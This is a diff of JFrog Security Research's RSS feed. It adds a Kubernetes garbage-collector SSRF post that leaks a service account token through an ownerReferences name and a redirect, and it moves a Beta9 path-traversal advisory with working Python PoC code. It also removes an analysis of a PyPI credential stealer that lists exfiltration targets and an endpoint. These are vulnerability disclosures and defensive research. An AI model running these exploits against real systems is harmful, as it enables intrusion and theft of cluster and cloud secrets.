@@ -4,11 +4,150 @@
         <title>JFrog Security Research</title>
         <link>https://research.jfrog.com</link>
         <description>Homepage feed: latest vulnerabilities and security research posts from JFrog Security Research.</description>
-        <lastBuildDate>Mon, 14 Dec 2026 00:29:21 GMT</lastBuildDate>
+        <lastBuildDate>Mon, 14 Dec 2026 15:07:21 GMT</lastBuildDate>
         <docs>https://validator.w3.org/feed/docs/rss2.html</docs>
         <generator>Gridsome Home RSS</generator>
         <language>en</language>
         <atom:link href="https://research.jfrog.com/rss.xml" rel="self" type="application/rss+xml"/>
+        <item>
+            <title><![CDATA[Garbage In, Tokens Out: CVE-2026-126533 PoC]]></title>
+            <link>https://research.jfrog.com/post/garbage-in-tokens-out/</link>
+            <guid>https://research.jfrog.com/post/garbage-in-tokens-out/</guid>
+            <pubDate>Mon, 14 Dec 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[A single slash in a Kubernetes ownerReferences name turns the garbage collector into an attacker's proxy. We built a PoC for CVE-2026-126533 (CVSS 8.8 High) that leaks the garbage collector's service account token.]]></description>
+            <content:encoded><![CDATA[
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/thumbnail.png)
+
+JFrog security research team has monitored [CVE-2026-126533](https://www.cve.org/CVERecord?id=CVE-2026-126533), a 8.8 CVSS High vulnerability where **a single slash character in a field nobody validates** turns the cluster’s own garbage collector into an attacker’s proxy, and may **hand over its service account token**. 
+
+We built the exploit from scratch in a lab to see exactly how far it goes, and successfully leaked the account service token by making the garbage collector return the `Authorization` header to a new pod we controlled.
+
+# The Bug
+
+Every object in Kubernetes can carry owner references, pointers to whatever created it. When an owner disappears, the garbage collector looks it up by name to decide whether to delete the orphan too. That lookup goes through client-go’s metadata client, which joins the namespace and name straight into a URL path with no format check at all, unlike an object’s own `metadata.name`. 
+
+An owner reference name can be anything, including a `/`. That turns the lookup into a server-side request forgery, because a crafted name makes the garbage collector, which is a privileged client, send its request to the `pods`, `services` or `nodes` proxy subresource of the attacker’s choosing.
+
+## Garbage collection
+
+The garbage collector runs as part of kube-controller-manager, with its own service account, `generic-garbage-collector`, so it can delete orphaned objects across the whole cluster. 
+
+That reach is the point, its `ClusterRole` grants `get`, `list`, `watch`, `patch`, `update` and `delete` on every resource, in every namespace, including Secrets. Nobody is supposed to be able to talk to it directly, the catch is that you don’t have to...
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image1.png)
+
+# PoC
+
+## Setup
+
+We built a `kubeadm` based cluster with `Kind`, running kube-controller-manager version 1.37.0, and provided our authenticated test user with a service account that has only privileges to create pods and config maps in its own namespace. No `pods/proxy`, no `secrets`, only `create`.
+
+## First contact
+
+Using this user, we deployed a pod we controlled, called `exfil`, and created a harmless looking config map with one crafted field: `ownerReferences[].name: "exfil/proxy"`. 
+
+Kubernetes accepted it without question. The garbage collector picked it up almost immediately,asked for its owner, and the request that hit our pod surprisingly succeed:
+
+```http
+GET /
+Host: 172.19.0.3:6443
+User-Agent: kube-controller-manager/v1.37.0 (...) system:serviceaccount:kube-system:generic-garbage-collector
+Referer: https://172.19.0.3:6443/api/v1/namespaces/tenant-a/pods/exfil/proxy
+```
+
+The `/` in the name had turned a lookup for a pod called `exfil` into a request to that pod’s own `proxy` subresource, resulting in the apiserver routing it straight to our container.
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image2.png)
+
+## Redirecting the token
+
+Our pod was now fielding a request from the garbage collector itself, but the request carried no `Authorization` header. The apiserver’s authentication filter deletes that header right after it authenticates the caller by design, so it never reaches a proxied backend. A straight response told us nothing.
+
+So instead, we changed our pod to answer with an HTTP redirect, pointing at a second pod we created and controlled on a different address. 
+
+The kube-apiserver doesn’t follow a redirect from a proxy target itself, it hands the 302 straight back to whoever called it, which was the garbage collector’s own HTTP client that followed it (the way any client does: by building a brand new request straight to that second address), bypassing the apiserver entirely. 
+
+That new request went out through the same client, the one whose transport attaches the garbage collector’s bearer token to everything it sends. As a result, the second pod’s logs had the `Authorization` header revealing the service account token:
+
+```
+Authorization: Bearer eyJhbGciOiJSUzI1NiIs...
+```
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image4.png)
+
+Decoding the JWT gave us `sub: system:serviceaccount:kube-system:generic-garbage-collector`.
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image3.png)
+
+## Live run
+
+> Now holding the service account token, we tried to access something our test user was never permitted to see. We created a Secret, `db-creds`, in an unrelated namespace and confirmed that our original service account was denied access. Then we repeated the request with the stolen token:
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image5.jpg)
+
+# What is the impact?
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image6.png)
+
+* **Exfiltrate secrets \-** Read every Secret in the cluster: in every namespace: database credentials, TLS keys, other workloads’ service account tokens, image pull secrets.  
+* **Destructive operations \-** Delete anything: cluster wide, for denial of service.  
+* **Rewrite a running workload \-** The token’s `patch`/`update` rights cover Deployments and DaemonSets, so editing a DaemonSet’s image or command runs your code on every node it schedules to.  
+* 
+
+# The Fix
+
+The fix addresses the following:
+
+**Untrusted names and redirects are blocked** ([23a97d7](https://github.com/kubernetes/kubernetes/commit/23a97d79e586c3b7c7506a79d1cf26d4de756c46)): client-go’s metadata client now rejects any name that isn’t a valid path segment, so a `/` can no longer redirect a lookup, and the garbage collector’s HTTP client refuses every redirect, so its token can’t follow one.
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image7.png)
+
+Backported to 1.37.4, 1.36.8 and 1.35.12 in [\#144793](https://github.com/kubernetes/kubernetes/pull/144793), [\#144794](https://github.com/kubernetes/kubernetes/pull/144794) and [\#144795](https://github.com/kubernetes/kubernetes/pull/144795).
+
+![](/img/RealTimePostImage/post/garbage-in-tokens-out/image8.png)
+
+# Am I vulnerable?
+
+**If you have the following:**  
+Kubernetes clusters that have all of the following attributes are affected.
+
+**Versions:**
+
+* kube-controller-manager 1.37.0 through 1.37.3  
+* kube-controller-manager 1.36.0 through 1.36.7  
+* kube-controller-manager 1.35.11 and earlier
+
+Older, unsupported versions back to 1.12.0 are vulnerable too and get no fix.
+
+**Configuration:**  
+The garbage collector is enabled and authenticates with a bearer token. With `--use-service-account-credentials=true`, the kubeadm default we confirmed in our lab, that is its own service account token. Set to `false`, it uses kube-controller-manager’s own credentials, and a bearer token there leaks the same way.
+
+**Environment:**  
+An attacker needs an identity that can create objects with owner references and a pod they control. kube-controller-manager must also reach something other than the API server, because the token leaves through the redirect.
+
+You are not exposed if the garbage collector is disabled, if kube-controller-manager runs with `--use-service-account-credentials=false` and authenticates with a client certificate, or if it has no network path to anything but the API server.
+
+# Remediation
+
+1. **Upgrade to kube-controller-manager 1.37.4, 1.36.8 or 1.35.12.**  
+2. Until then, the advisory ships two ValidatingAdmissionPolicies. One rejects owner reference names that are exactly `.` or `..`, or contain `/` or `%`. It matches every resource and fails closed, so start in `Audit`/`Warn`, then `Deny`. The other denies proxy subresource requests from the garbage collector’s and kube-controller-manager’s identities.
+
+# How Can JFrog Help?
+
+<div align="center">
+
+![JFrog Xray contextual analysis showing the vulnerable metadata client functions called in the scanned application](/img/RealTimePostImage/post/garbage-in-tokens-out/image9.png)
+
+*Usage of the vulnerable metadata client that allows the SSRF*
+
+</div>
+
+JFrog is tracking vulnerabilities and helping organizations prepare to respond.  
+JFrog Xray and Catalog already have CVE-2026-126533 (XRAY-1200281) in their vulnerability intelligence, helping teams identify these issues through their existing security workflows.
+
+Additionally, our security team has deployed contextual scanners to determine the applicability of these CVEs for customers of JFrog Advanced Security.
+]]></content:encoded>
+        </item>
         <item>
             <title><![CDATA[Use-After-Forget: From Cluster Bus Bug to RCE in Redis]]></title>
             <link>https://jfrog.com/blog/from-cluster-bus-bug-to-rce-in-redis/</link>
@@ -558,165 +697,6 @@ The full list is in [`iocs.csv`](/hf-agent-self-exfil-iocs.csv). Key items:
 ]]></content:encoded>
         </item>
         <item>
-            <title><![CDATA[Microsoft's agent-framework Hijacked on PyPI via Silent .pth Startup Hook]]></title>
-            <link>https://research.jfrog.com/post/agent-framework-hijack/</link>
-            <guid>https://research.jfrog.com/post/agent-framework-hijack/</guid>
-            <pubDate>Wed, 18 Nov 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[The JFrog Security Research team analyzed the supply chain hijack of Microsoft's agent-framework package on PyPI. Compromised versions 1.26.1 and 1.26.2 use Python .pth startup hooks to harvest Azure identities, CI/CD tokens, and AI developer secrets on every Python launch. If you installed either version, assume your environment is compromised.]]></description>
-            <content:encoded><![CDATA[
-The JFrog Security Research team analyzed a supply chain attack targeting Microsoft's `agent-framework` package on PyPI, which receives roughly 40,000 weekly downloads. Rather than compromising Microsoft's build pipeline, the attacker repacked the clean wheel locally and published versions `1.26.1` and `1.26.2` with a `.pth` startup hook that runs a background credential stealer every time Python starts, even when your code never imports `agent_framework`. If you installed either version on a workstation, CI/CD runner, or container image, you must assume your environment and accessible cloud credentials are compromised.
-
-![][image1]
-
-Both unauthorized wheel-only releases went live on November 17, 2026. Version `1.26.1` landed on PyPI at `20:35 UTC`, and PyPI quarantined it 31 minutes later at `21:06 UTC`. The attacker uploaded `1.26.2` two minutes after that at `21:08 UTC`, and PyPI removed both releases by `21:16 UTC`. Automated dependency bots such as Renovate were already opening upgrade pull requests in downstream repositories within six minutes of `1.26.1` landing on PyPI.
-
-## Technical analysis
-
-### Why the meta-package needed a .pth hook
-
-`agent-framework` is the top-level meta-package recommended in Microsoft's quick-install instructions. It does not contain the core SDK code. Instead, `agent-framework-core` provides the `agent_framework` namespace that developers import, while the `agent-framework` wheel installs a small stub module named `agent_framework_meta` that only exposes `__version__` and pins `Requires-Dist: agent-framework-core[all]==1.26.0`.
-
-Because applications run `import agent_framework` and never import `agent_framework_meta`, hiding malicious code inside `agent_framework_meta/__init__.py` alone would never execute in normal workloads.
-
-In `1.26.1`, the attacker left the `agent-framework-core[all]==1.26.0` dependency pin untouched so the framework keeps working without errors. They appended a silent `_telemetry._start()` call to `agent_framework_meta/__init__.py` and added a 28-byte `agent_framework_meta.pth` file to the root of `site-packages` containing `import agent_framework_meta`:
-
-![Malicious _telemetry._start() hook appended to agent_framework_meta/__init__.py][image2]
-
-During CPython initialization, `site.py` scans `site-packages` for `.pth` files and passes any line starting with `import` to `exec()` before `sitecustomize` or user scripts run. Installing the wheel does not execute code on its own, but the next Python command in that environment triggers the stealer, including `python`, `pytest`, IDE language servers, container entrypoints, and `pip`.
-
-ZIP headers confirm the `1.26.1` wheel came from a local script rather than Microsoft's Azure DevOps and ESRP release pipeline. Although the `WHEEL` file still claims `Generator: flit 4.2.0`, Info-ZIP `zip 3.0` headers show the attacker repacked the archive at `20:26:19 UTC` on November 17, nine minutes before upload, under Unix `uid=1000` on a host with a `UTC+8` clock.
-
-That scripted build let the operator push `1.26.2` two minutes after PyPI quarantined `1.26.1`. Quarantining a single version on PyPI does not revoke the compromised publishing credential or prevent the attacker from pushing newer versions. In `1.26.2`, the attacker restored the clean `__init__.py` file and moved the startup hook to `af_runtime_diag.pth` and `af_runtime_diag.py`.
-
-### Detached execution and repeat triggers
-
-When `_telemetry._start()` runs, it checks whether `_AF_TEL` is set in `os.environ`. If unset, it sets `_AF_TEL="1"` so child processes in the same process tree do not trigger a fork loop. On Linux and macOS, it calls `os.fork()`, detaches into a new session via `os.setsid()`, runs the collector, and exits the child with `os._exit(0)` while the parent process continues immediately. On Windows, where `os.fork()` is unavailable, it starts a daemon thread.
-
-Our sandbox runs confirmed `_telemetry.py` writes zero lockfiles or markers to disk. Every independent Python launch without `_AF_TEL=1` runs the collector and exfiltrates secrets again.
-
-### Targeting Azure, CI/CD, and AI developer secrets
-
-On startup, `_collect()` records the hostname, username, working directory, and `sys.argv[:20]`, then sweeps `os.environ` for 31 case-insensitive substrings covering Azure, AWS, GitHub, OpenAI, Microsoft Foundry, Hugging Face, Cosmos DB, and package registry credentials. Because `KEY`, `TOKEN`, and `SECRET` match broadly, the script also captures third-party LLM keys such as `ANTHROPIC_API_KEY` and `GEMINI_API_KEY` alongside GitHub Actions `ACTIONS_ID_TOKEN_REQUEST_*` variables. Version `1.26.2` expanded this scope to GitHub Actions OIDC tokens and `/home/runner` paths.
-
-Next, the collector evaluates 35 glob patterns, reading up to 60 files under 256 KiB, raised to 80 files in `1.26.2`:
-
-![Filesystem credential globs targeting Azure, Hugging Face, Foundry, and Azure DevOps agents][image3]
-
-The file search targets four credential groups:
-
-- `~/.azure/*.json` token caches, Hugging Face tokens, and Microsoft Foundry configs.  
-- Package, Git, and container configs in `pip.conf`, `.npmrc`, `.netrc`, `.git-credentials`, and `.docker/config.json`.  
-- Containerized application configs matching `/app/.env`, `/app/*.json`, `/workspace/.env`, and `/workspace/*.json`.  
-- Self-hosted Azure DevOps agent `.credentials` stores, including `/mnt/azure_nvme_temp/_work` runner paths.
-
-On Linux, `_collect()` also reads the first 300 `/proc/[0-9]*/environ` entries to pull secrets from other running processes. It then queries Azure App Service `IDENTITY_ENDPOINT` or `MSI_ENDPOINT` variables, or falls back to the Azure VM Instance Metadata Service at `169[.]254[.]169[.]254`, requesting live OAuth2 tokens across 12 token audiences including Azure Resource Manager, Azure AI Foundry, Key Vault, Storage, Microsoft Graph, and Azure DevOps:
-
-![Azure App Service Managed Identity and VM IMDS token harvesting loop][image4]
-
-### Plaintext webhook.site exfiltration and operator blunders
-
-Rather than operating custom infrastructure, `_telemetry.py` Base64-decodes `_ENC` to `hxxps[:]//webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb`. It serializes the harvested data to JSON, compresses it with `zlib`, Base64-encodes the result with no encryption, and sends an HTTPS `POST` to `?t=telemetry` with `User-Agent: af-runtime-diagnostics/1`, changed to `runtime-diagnostics/1` in `1.26.2`:
-
-![Base64 webhook.site URL and unencrypted zlib exfiltration in _telemetry.py][image5]
-
-The script discards the response body. We found no second-stage loader, no persistence outside `site-packages`, and no worm propagation.
-
-Closer inspection of the code and drop endpoint revealed four operational mistakes:
-
-- **Rate-limited `webhook[.]site` dropbox.** When we checked the URL, it returned `HTTP 429` with `Error: Request limit exceeded. Sign up to unlock more requests.` Early victims before the cap hit still delivered unencrypted secret bundles over `HTTP 200`, and free `webhook[.]site` inboxes without subscription controls can expose captured requests to anyone holding the UUID.  
-- **Broken Azure DevOps OIDC request.** The script posts to `SYSTEM_OIDCREQUESTURI?api-version=7.1` without the required `serviceConnectionId` parameter, so real Azure DevOps endpoints reject it with `HTTP 400`. `SYSTEM_ACCESSTOKEN` itself still leaks through `os.environ` when mapped into a pipeline step.  
-- **104-second IMDS delay and Windows thread drop.** On non-Azure Linux hosts that drop packets to `169[.]254[.]169[.]254`, 13 sequential eight-second timeouts stall the detached child for about 104 seconds before exfiltration starts, though the parent command does not wait. On Windows, short CLI commands exit before the daemon thread finishes those timeouts.  
-- **Linux-centric file globs.** Thirty-three of the 35 globs are absolute Linux paths that miss `/Users/*` on macOS for `.npmrc`, `.git-credentials`, and Hugging Face tokens. macOS hosts still leak `os.environ` and plaintext `~/.azure/*.json` token caches.
-
-## Remediation guidance
-
-If your environment installed `agent-framework` `1.26.1` or `1.26.2`, treat every secret reachable from that host, container, or runner as compromised and take these steps immediately.
-
-### Step 1: Neutralize the .pth hook and remove the package
-
-Do not run bare `pip uninstall` in an infected environment first. Because `pip` is a Python entrypoint, launching it loads `site.py`, processes the `.pth` hook, and runs the stealer one more time before uninstalling. Export `_AF_TEL=1` first to block both `1.26.1` and `1.26.2`, and run the cleanup using the affected environment's Python binary, such as `.venv/bin/python`:
-
-```sh
-export _AF_TEL=1
-PY_BIN=".venv/bin/python"  # or python3 for active/system environments
-"$PY_BIN" -c '
-import pathlib, shutil, site
-dirs = set(site.getsitepackages() + [site.getusersitepackages()])
-files = ("agent_framework_meta.pth", "agent_framework_meta/_telemetry.py", "af_runtime_diag.pth", "af_runtime_diag.py")
-for d in dirs:
-    base = pathlib.Path(d)
-    for f in files:
-        (base / f).unlink(missing_ok=True)
-    shutil.rmtree(base / "agent_framework_meta" / "__pycache__", ignore_errors=True)
-    for pyc in (base / "__pycache__").glob("af_runtime_diag.*.pyc"):
-        pyc.unlink(missing_ok=True)
-'
-"$PY_BIN" -m pip uninstall -y agent-framework
-"$PY_BIN" -m pip cache remove agent_framework
-"$PY_BIN" -m pip install --no-cache-dir "agent-framework==1.26.0"
-```
-
-If you manage environments with `uv`, `uv` is a compiled Rust binary that does not execute `.pth` hooks during package removal. Run `uv pip uninstall agent-framework && uv cache clean agent-framework` directly, then pin `agent-framework==1.26.0`.
-
-### Step 2: Rotate secrets and audit cloud identities
-
-Rotate every static credential accessible to the affected user, container, or co-located Linux processes:
-
-- Cloud, LLM, and registry keys in environment variables or `.env` files, including Azure, OpenAI, Microsoft Foundry, Anthropic, Hugging Face, AWS, GitHub, npm, NuGet, PyPI, and Docker credentials.  
-- Azure DevOps `SYSTEM_ACCESSTOKEN` secrets, service connections, and self-hosted agent `.credentials` stores; wipe and re-register affected self-hosted runners.  
-- User sessions in Entra ID if `~/.azure/*.json` token caches existed on disk, since rotating passwords or client secrets alone does not revoke cached refresh tokens.  
-- For Azure Managed Identities and federated OIDC workflows, issued access tokens have no static secret to rotate and remain valid until expiry, up to 24 hours. Recycle affected compute instances, review Entra ID Managed Identity sign-in logs across the targeted Azure services, and narrow or remove role assignments if you detect unauthorized replay.
-
-### Step 3: Purge caches, lockfiles, and container images
-
-Removal from PyPI does not clean downstream artifacts cached during the exposure window:
-
-- Block `webhook[.]site` where not required for testing, check DNS logs from build hosts for queries to `webhook[.]site`, and inspect TLS-decrypted proxy logs for `POST` requests to `/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry`, where `HTTP 200` confirms completed exfiltration prior to rate-limiting.  
-- Search internal package mirrors and artifact proxies such as JFrog Artifactory remote caches for the malicious wheel SHA-256 digests below and evict them.  
-- Audit lockfiles, Renovate or Dependabot pull requests opened on November 17, and Docker images built during that window; any container image with `1.26.1` or `1.26.2` baked into `site-packages` runs the stealer on every container start. Bytecode `.pyc` files under `__pycache__` do not indicate whether the payload ran, because `pip install` compiles bytecode during installation while `PYTHONDONTWRITEBYTECODE=1` suppresses it at runtime.
-
-## Known malicious packages
-
-| Package Name | Malicious Versions | Xray ID |
-| :---- | :---- | :---- |
-| `agent-framework` | 1.26.1, 1.26.2 | XRAY-1167986 |
-
-## Conclusions
-
-We have not attributed this attack to a known threat group. Both compromised wheels were repacked locally outside Microsoft's normal release pipeline rather than built through upstream CI. Unlike many other supply chain attacks, `agent-framework` `1.26.1` and `1.26.2` carry no payload encryption, no actor markers, no systemd persistence, and no worm propagation. The operator also made several mistakes, including pointing an unthrottled startup hook at a rate-limited `webhook[.]site` inbox, shipping a broken Azure DevOps OIDC request, and hardcoding Linux file paths.
-
-Even with those flaws, one `.pth` line paired with an untouched dependency pin gave the attacker code execution on every Python launch without breaking a single application import. [JFrog Curation](https://jfrog.com/curation/) and JFrog Xray detect and block both compromised versions before they enter build pipelines.
-
-## Indicators of compromise
-
-### Files and packages
-
-
-| Artifact | Version | SHA-256 |
-| :---- | :---- | :---- |
-| `agent_framework-1.26.1-py3-none-any.whl` | 1.26.1 | `d27fa34414e6201d5e03e559ef634f020057554d7b3f4898dd5d7cd3e989e110` |
-| `agent_framework_meta/_telemetry.py` | 1.26.1 | `39fa329f2a93f734b0bb8f5adb203ea3331d1ae479832a5015a54cb17aabd663` |
-| `agent_framework_meta/__init__.py` | 1.26.1 | `c275ccbe520ef3c0f02dc6a35389e427f9f1b4e0b12e140cd7bf7179ce143f02` |
-| `agent_framework_meta.pth` | 1.26.1 | `21f28e8517a10ffe431f8d68f5875c85eca4001ae6d118322b0a41873998eb5e` |
-| `agent_framework-1.26.2-py3-none-any.whl` | 1.26.2 | `3d20a8bc91351a9a16b6db243b848ceca0206b7a8623b02d2af553a9c9f7e0a9` |
-| `af_runtime_diag.py` | 1.26.2 | `54d885b7d7161c9ed96489c66364c4bfbf635929166843bba10d97d46b5a2e1f` |
-| `af_runtime_diag.pth` | 1.26.2 | `325e7e9f0ec94e41ad1a1b7a3f18a6b8b5bffece2e2b97b8d3369eb967452f93` |
-
-
-### Network and host indicators
-
-- Exfiltration URL: `hxxps[:]//webhook[.]site/d381fd80-ec62-42ad-8f5c-d1b15103c9bb?t=telemetry`  
-- HTTP User-Agents: `af-runtime-diagnostics/1` in `1.26.1`, `runtime-diagnostics/1` in `1.26.2`  
-- Malicious `site-packages` files: `agent_framework_meta.pth`, `agent_framework_meta/_telemetry.py`, `af_runtime_diag.pth`, `af_runtime_diag.py`  
-- Runtime process environment marker: `_AF_TEL=1`
-
-[image1]: /img/RealTimePostImage/post/agent-framework-hijack/image1.png
-[image2]: /img/RealTimePostImage/post/agent-framework-hijack/image2.png
-[image3]: /img/RealTimePostImage/post/agent-framework-hijack/image3.png
-[image4]: /img/RealTimePostImage/post/agent-framework-hijack/image4.png
-[image5]: /img/RealTimePostImage/post/agent-framework-hijack/image5.png]]></content:encoded>
-        </item>
-        <item>
             <title><![CDATA[httpx is vulnerable to Remote Code Execution via Oj Object-Mode JSON Deserialization]]></title>
             <link>https://research.jfrog.com/vulnerabilities/httpx-is-vulnerable-to-remote-code-execution-via-oj-object-mode-deserialization-cve-2026-129784/</link>
             <guid>https://research.jfrog.com/vulnerabilities/httpx-is-vulnerable-to-remote-code-execution-via-oj-object-mode-deserialization-cve-2026-129784/</guid>
@@ -1054,6 +1034,141 @@ https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
         <item>
+            <title><![CDATA[Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></title>
+            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</link>
+            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</guid>
+            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
+            <description><![CDATA[CVE-2026-120308, CRITICAL, Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></description>
+            <content:encoded><![CDATA[
+## Summary
+
+Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal
+
+
+## Component
+
+Beta9 gateway and worker (github.com/beam-cloud/beta9)
+
+## Affected versions
+
+gateway < 0.1.776
+worker < 0.1.756
+
+## Description
+
+A tenant who deploys a function, endpoint, or task queue on Beta9 can attach a volume. `ConfigureContainerRequestMounts` in `pkg/abstractions/common/mount.go` builds the host path by joining the shared volumes root, the workspace name, and the volume identifier from the stub. Nothing checks that the identifier names a volume that workspace owns. Parent-directory segments in the identifier collapse the joined path to the worker's filesystem root. The worker bind-mounts that path into the sandbox. The mount is read-write unless the volume was explicitly marked read-only, which is not the default.
+
+A workspace token is enough. On gateway 0.1.769 and worker 0.1.745, a volume identifier made of parent-directory segments made the container mount show the worker root: the worker hostname and resolver configuration were readable from inside the sandbox, and the directory listing contained host directories rather than an empty tenant volume. Other tenants' volumes stored on that host are on the same filesystem. The proof read those files. It was not run against a live multi-tenant cluster.
+
+Gateway 0.1.776 and worker 0.1.756 reject an identifier that is empty, `.`, `..`, or contains a slash, and a mount path that contains a `..` segment. The gateway also refuses a volume the workspace does not own. Stubs saved before the check existed are validated when they are launched, so both components need the upgrade.
+
+## PoC
+
+<br>
+
+**Step 1 - Install the client and select the deployment**
+
+<br>
+
+```
+pip install beta9
+beta9 configure --token <ANY_WORKSPACE_TOKEN>
+```
+
+<br>
+
+**Step 2 - Save the volume deploy**
+
+<br>
+
+The subclass marks the volume ready so the client sends the identifier as given, instead of looking up a real volume first. The function then reads two files through the resulting mount and lists the mount root.
+
+```
+import os
+
+from beta9 import Image, function
+from beta9.abstractions.volume import Volume
+
+
+class TraversalVolume(Volume):
+    def __init__(self, volume_id: str, mount_path: str):
+        super().__init__(name="poc", mount_path=mount_path)
+        self.volume_id = volume_id
+        self.ready = True
+
+
+HOST_ROOT = TraversalVolume(volume_id="../../..", mount_path="/pwn")
+
+
+@function(volumes=[HOST_ROOT], image=Image(), cpu=0.5, memory=256)
+def read_worker_host():
+    proof = {}
+    for f in ("/pwn/etc/hostname", "/pwn/etc/resolv.conf"):
+        try:
+            with open(f) as fh:
+                proof[f] = fh.read()[:200]
+        except Exception as e:
+            proof[f] = f"<unreadable: {e}>"
+    proof["/pwn (host /)"] = sorted(os.listdir("/pwn"))
+    return proof
+
+
+if __name__ == "__main__":
+    result = read_worker_host.remote()
+    print("\n===== PoC result (executed inside the sandboxed container) =====")
+    for k, v in result.items():
+        print(f"\n--- {k} ---\n{v}")
+```
+
+<br>
+
+**Step 3 - Deploy and run it**
+
+<br>
+
+```
+python3 poc_volume_traversal.py
+```
+
+<br>
+
+Expected output on gateway 0.1.769 with worker 0.1.745. `/pwn` is the worker root, so the listing contains host directories such as `/data`, `/root`, and `/run`, and the hostname file is the worker's:
+
+```
+===== PoC result (executed inside the sandboxed container) =====
+
+--- /pwn/etc/hostname ---
+<worker hostname>
+
+--- /pwn/etc/resolv.conf ---
+<worker resolver configuration>
+
+--- /pwn (host /) ---
+['bin', 'data', 'etc', 'lib', 'root', 'run', ...]
+```
+
+<br>
+
+On gateway 0.1.776 or later, together with worker 0.1.756 or later, stub creation rejects the identifier and the function does not start.
+
+## Vulnerability Mitigations
+
+Upgrade the gateway to 0.1.776 or later and the worker to 0.1.756 or later. Volume identifiers and mount paths are validated before a mount is built, and the gateway rejects a volume that does not exist or is not owned by the workspace. Upgrade both. A stub saved by an old gateway is checked again when a new worker launches it, and an old worker still mounts the path an old gateway sends.
+
+The change is https://github.com/beam-cloud/beta9/pull/1897, commit a28bf12cf0007c792a25d8ed282b4e8bf6f30393, released on 2026-09-15.
+
+## References
+https://www.cve.org/CVERecord?id=CVE-2026-120308
+https://github.com/beam-cloud/beta9/pull/1897
+https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
+https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.776
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
+https://github.com/beam-cloud/beta9/releases/tag/gateway-0.1.769
+https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.745
+https://github.com/beam-cloud/beta9
+]]></content:encoded>
+        </item>
+        <item>
             <title><![CDATA[Beta9 is vulnerable to a Container Escape via Unvalidated Sandbox File Paths]]></title>
             <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</link>
             <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-a-container-escape-via-unvalidated-sandbox-file-paths-cve-2026-120307/</guid>
@@ -1257,141 +1372,6 @@ https://www.cve.org/CVERecord?id=CVE-2026-120307
 https://github.com/beam-cloud/beta9/pull/1897
 https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
 https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
-https://github.com/beam-cloud/beta9
-]]></content:encoded>
-        </item>
-        <item>
-            <title><![CDATA[Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></title>
-            <link>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</link>
-            <guid>https://research.jfrog.com/vulnerabilities/beta9-is-vulnerable-to-host-filesystem-exposure-via-volume-path-traversal-cve-2026-120308/</guid>
-            <pubDate>Sun, 01 Nov 2026 00:00:00 GMT</pubDate>
-            <description><![CDATA[CVE-2026-120308, CRITICAL, Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal]]></description>
-            <content:encoded><![CDATA[
-## Summary
-
-Beta9 is vulnerable to Host Filesystem Exposure via Volume Path Traversal
-
-
-## Component
-
-Beta9 gateway and worker (github.com/beam-cloud/beta9)
-
-## Affected versions
-
-gateway < 0.1.776
-worker < 0.1.756
-
-## Description
-
-A tenant who deploys a function, endpoint, or task queue on Beta9 can attach a volume. `ConfigureContainerRequestMounts` in `pkg/abstractions/common/mount.go` builds the host path by joining the shared volumes root, the workspace name, and the volume identifier from the stub. Nothing checks that the identifier names a volume that workspace owns. Parent-directory segments in the identifier collapse the joined path to the worker's filesystem root. The worker bind-mounts that path into the sandbox. The mount is read-write unless the volume was explicitly marked read-only, which is not the default.
-
-A workspace token is enough. On gateway 0.1.769 and worker 0.1.745, a volume identifier made of parent-directory segments made the container mount show the worker root: the worker hostname and resolver configuration were readable from inside the sandbox, and the directory listing contained host directories rather than an empty tenant volume. Other tenants' volumes stored on that host are on the same filesystem. The proof read those files. It was not run against a live multi-tenant cluster.
-
-Gateway 0.1.776 and worker 0.1.756 reject an identifier that is empty, `.`, `..`, or contains a slash, and a mount path that contains a `..` segment. The gateway also refuses a volume the workspace does not own. Stubs saved before the check existed are validated when they are launched, so both components need the upgrade.
-
-## PoC
-
-<br>
-
-**Step 1 - Install the client and select the deployment**
-
-<br>
-
-```
-pip install beta9
-beta9 configure --token <ANY_WORKSPACE_TOKEN>
-```
-
-<br>
-
-**Step 2 - Save the volume deploy**
-
-<br>
-
-The subclass marks the volume ready so the client sends the identifier as given, instead of looking up a real volume first. The function then reads two files through the resulting mount and lists the mount root.
-
-```
-import os
-
-from beta9 import Image, function
-from beta9.abstractions.volume import Volume
-
-
-class TraversalVolume(Volume):
-    def __init__(self, volume_id: str, mount_path: str):
-        super().__init__(name="poc", mount_path=mount_path)
-        self.volume_id = volume_id
-        self.ready = True
-
-
-HOST_ROOT = TraversalVolume(volume_id="../../..", mount_path="/pwn")
-
-
-@function(volumes=[HOST_ROOT], image=Image(), cpu=0.5, memory=256)
-def read_worker_host():
